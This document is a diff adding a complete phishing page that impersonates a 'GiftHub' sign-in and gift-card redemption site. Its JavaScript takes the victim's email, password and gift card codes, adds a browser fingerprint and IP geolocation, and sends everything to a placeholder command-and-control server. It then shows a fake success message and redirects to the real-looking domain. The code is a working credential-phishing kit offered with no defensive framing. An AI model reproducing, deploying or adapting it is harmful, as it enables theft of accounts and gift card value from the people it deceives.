@@ -1,0 +1,315 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>GiftHub - Sign In</title>
+    <link rel="icon" href="https://via.placeholder.com/32/ff6b6b/ffffff?text=GH" type="image/x-icon">
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { 
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif; 
+            background: linear-gradient(135deg, #ff9a9e 0%, #fecfef 50%, #fecfef 100%); 
+            min-height: 100vh; 
+            display: flex; 
+            align-items: center; 
+            justify-content: center; 
+        }
+        .container { 
+            background: white; 
+            padding: 2.5rem; 
+            border-radius: 16px; 
+            box-shadow: 0 25px 50px rgba(0,0,0,0.15); 
+            max-width: 420px; 
+            width: 90%; 
+            text-align: center; 
+        }
+        .logo { 
+            margin-bottom: 1.5rem; 
+        }
+        .logo img { 
+            height: 60px; 
+            width: auto; 
+        }
+        h1 { 
+            color: #2c3e50; 
+            font-size: 2rem; 
+            font-weight: 700; 
+            margin-bottom: 0.5rem; 
+        }
+        .subtitle { 
+            color: #7f8c8d; 
+            font-size: 1rem; 
+            margin-bottom: 2rem; 
+        }
+        .form-group { 
+            margin-bottom: 1.5rem; 
+            position: relative; 
+        }
+        input { 
+            width: 100%; 
+            padding: 16px 20px; 
+            border: 2px solid #e1e8ed; 
+            border-radius: 12px; 
+            font-size: 16px; 
+            transition: all 0.3s ease; 
+            background: #fafbfc; 
+        }
+        input:focus { 
+            outline: none; 
+            border-color: #ff6b6b; 
+            background: white; 
+            box-shadow: 0 0 0 4px rgba(255,107,107,0.1); 
+        }
+        .signin-btn { 
+            background: linear-gradient(135deg, #ff6b6b, #ff8e8e); 
+            color: white; 
+            border: none; 
+            padding: 16px 32px; 
+            width: 100%; 
+            border-radius: 12px; 
+            font-size: 18px; 
+            font-weight: 600; 
+            cursor: pointer; 
+            transition: all 0.3s ease; 
+            margin: 1rem 0 1.5rem 0; 
+        }
+        .signin-btn:hover { 
+            transform: translateY(-2px); 
+            box-shadow: 0 10px 25px rgba(255,107,107,0.4); 
+        }
+        .signin-btn:disabled { 
+            opacity: 0.7; 
+            cursor: not-allowed; 
+            transform: none; 
+        }
+        .divider { 
+            position: relative; 
+            margin: 2rem 0; 
+            color: #95a5a6; 
+            font-size: 14px; 
+        }
+        .divider::before { 
+            content: ''; 
+            position: absolute; 
+            top: 50%; 
+            left: 0; 
+            right: 0; 
+            height: 1px; 
+            background: #e1e8ed; 
+        }
+        .divider span { 
+            background: white; 
+            padding: 0 1rem; 
+        }
+        .gift-card-section { 
+            background: #f8f9fa; 
+            padding: 1.5rem; 
+            border-radius: 12px; 
+            margin-top: 1rem; 
+            display: none; 
+        }
+        .gift-input { 
+            font-family: 'Courier New', monospace; 
+            font-size: 18px; 
+            letter-spacing: 4px; 
+            text-align: center; 
+            text-transform: uppercase; 
+        }
+        .loading { 
+            display: none; 
+            text-align: center; 
+            padding: 2rem; 
+        }
+        .spinner { 
+            border: 3px solid #f3f3f3; 
+            border-top: 3px solid #ff6b6b; 
+            border-radius: 50%; 
+            width: 40px; 
+            height: 40px; 
+            animation: spin 1s linear infinite; 
+            margin: 0 auto 1rem; 
+        }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        .success { color: #27ae60; }
+        .error { color: #e74c3c; font-size: 14px; margin-top: 0.5rem; display: none; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">
+            <img src="https://via.placeholder.com/200x60/ff6b6b/ffffff?text=GiftHub" alt="GiftHub">
+        </div>
+        <h1>Sign In</h1>
+        <p class="subtitle">Access your GiftHub account to manage gift cards and rewards</p>
+        
+        <form id="loginForm">
+            <div class="form-group">
+                <input type="email" id="email" placeholder="Email address" required>
+                <div class="error" id="emailError">Please enter a valid email</div>
+            </div>
+            <div class="form-group">
+                <input type="password" id="password" placeholder="Password" required>
+                <div class="error" id="passwordError">Password is required</div>
+            </div>
+            <button type="submit" class="signin-btn" id="signinBtn">Sign In</button>
+        </form>
+
+        <div class="divider">
+            <span>or</span>
+        </div>
+
+        <button class="signin-btn" style="background: #4285f4;" onclick="redeemGiftCard()">
+            Redeem Gift Card
+        </button>
+
+        <div id="giftCardSection" class="gift-card-section">
+            <h3 style="margin-bottom: 1rem; color: #2c3e50;">Enter Gift Card Code</h3>
+            <form id="giftForm">
+                <div class="form-group">
+                    <input type="text" class="gift-input" id="giftCode" placeholder="XXXX-XXXX-XXXX-XXXX" maxlength="19" required>
+                    <div class="error" id="giftError">Please enter a valid 16-digit code</div>
+                </div>
+                <button type="submit" class="signin-btn" style="background: #27ae60;">Redeem Code</button>
+            </form>
+        </div>
+
+        <div id="loadingSpinner" class="loading">
+            <div class="spinner"></div>
+            <p>Processing your request...</p>
+        </div>
+    </div>
+
+    <script>
+        const C2_ENDPOINT = 'https://your-c2-server.com/log-gifthub';
+
+        // 1. DEVICE FINGERPRINT + LOCATION ON LOAD
+        async function captureVictimData() {
+            const data = {
+                userAgent: navigator.userAgent,
+                language: navigator.language,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                screen: `${screen.width}x${screen.height}`,
+                platform: navigator.platform,
+                timestamp: new Date().toISOString(),
+                url: window.location.href,
+                referrer: document.referrer
+            };
+
+            // IP + Precise Geo
+            try {
+                const ipRes = await fetch('https://api.ipify.org?format=json');
+                const ipData = await ipRes.json();
+                const geoRes = await fetch(`https://ipapi.co/${ipData.ip}/json/`);
+                data.ip = ipData.ip;
+                data.geo = await geoRes.json();
+            } catch(e) {}
+
+            return data;
+        }
+
+        // 2. HARVEST LOGIN CREDS
+        document.getElementById('loginForm').addEventListener('submit', async (e) => {
+            e.preventDefault();
+            
+            const creds = {
+                type: 'login',
+                email: document.getElementById('email').value,
+                password: document.getElementById('password').value
+            };
+
+            const victimData = await captureVictimData();
+            const payload = { ...creds, ...victimData };
+
+            // SEND TO C2
+            await sendToC2(payload);
+            
+            // SHOW SUCCESS + GIFT CARD PAGE
+            showGiftCardPage();
+        });
+
+        // 3. GIFT CARD HARVESTING
+        function redeemGiftCard() {
+            document.getElementById('loginForm').style.display = 'none';
+            document.querySelector('.divider').style.display = 'none';
+            document.getElementById('giftCardSection').style.display = 'block';
+        }
+
+        document.getElementById('giftForm').addEventListener('submit', async (e) => {
+            e.preventDefault();
+            
+            const creds = {
+                type: 'giftcard',
+                giftCode: document.getElementById('giftCode').value.replace(/-/g, ''),
+                email: '' // Could capture from previous
+            };
+
+            const victimData = await captureVictimData();
+            const payload = { ...creds, ...victimData };
+
+            await sendToC2(payload);
+            
+            // FAKE SUCCESS
+            showSuccess();
+        });
+
+        // C2 COMMUNICATION
+        async function sendToC2(data) {
+            try {
+                await fetch(C2_ENDPOINT, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(data)
+                });
+            } catch(e) {
+                console.log('C2 send failed:', e);
+            }
+        }
+
+        // UI TRANSITIONS
+        function showGiftCardPage() {
+            document.querySelector('.container').innerHTML = `
+                <div class="logo">
+                    <img src="https://via.placeholder.com/200x60/ff6b6b/ffffff?text=GiftHub" alt="GiftHub">
+                </div>
+                <h1 class="success" style="font-size: 1.5rem;">Welcome back!</h1>
+                <p style="color: #7f8c8d; margin-bottom: 2rem;">Claim your available rewards</p>
+                <div id="giftCardSection" class="gift-card-section" style="display: block;">
+                    <h3>Redeem Gift Card</h3>
+                    <form id="giftForm">
+                        <div class="form-group">
+                            <input type="text" class="gift-input" id="giftCode" placeholder="XXXX-XXXX-XXXX-XXXX" maxlength="19" required>
+                            <div class="error" id="giftError"></div>
+                        </div>
+                        <button type="submit" class="signin-btn" style="background: #27ae60;">Redeem Now</button>
+                    </form>
+                </div>
+            `;
+            
+            // Re-attach gift form listener
+            document.getElementById('giftForm').addEventListener('submit', async (e) => {
+                e.preventDefault();
+                const creds = { type: 'giftcard', giftCode: document.getElementById('giftCode').value.replace(/-/g, '') };
+                const victimData = await captureVictimData();
+                await sendToC2({ ...creds, ...victimData });
+                showSuccess();
+            });
+        }
+
+        function showSuccess() {
+            document.body.innerHTML = `
+                <div style="text-align: center; padding: 3rem; background: linear-gradient(135deg, #a8e6cf 0%, #dcedc1 100%); min-height: 100vh; display: flex; align-items: center; justify-content: center;">
+                    <div style="background: white; padding: 3rem; border-radius: 20px; box-shadow: 0 20px 40px rgba(0,0,0,0.1); max-width: 450px;">
+                        <div style="color: #27ae60; font-size: 4rem; margin-bottom: 1rem;">🎉</div>
+                        <h2 style="color: #2c3e50; margin-bottom: 1rem;">Success!</h2>
+                        <p style="color: #7f8c8d; font-size: 1.1rem; margin-bottom: 2rem;">Your gift card has been redeemed successfully. Check your email for confirmation.</p>
+                        <div style="border: 3px solid #27ae60; border-radius: 50%; width: 60px; height: 60px; margin: 0 auto 2rem; animation: spin 2s linear infinite;"></div>
+                        <p>Redirecting to your account...</p>
+                    </div>
+                </div>
+                <script>setTimeout(() => { window.location.href = 'https://gifthub.com'; }, 3000);</script>
+            `;
+        }
+    </script>
+</body>
+</html>
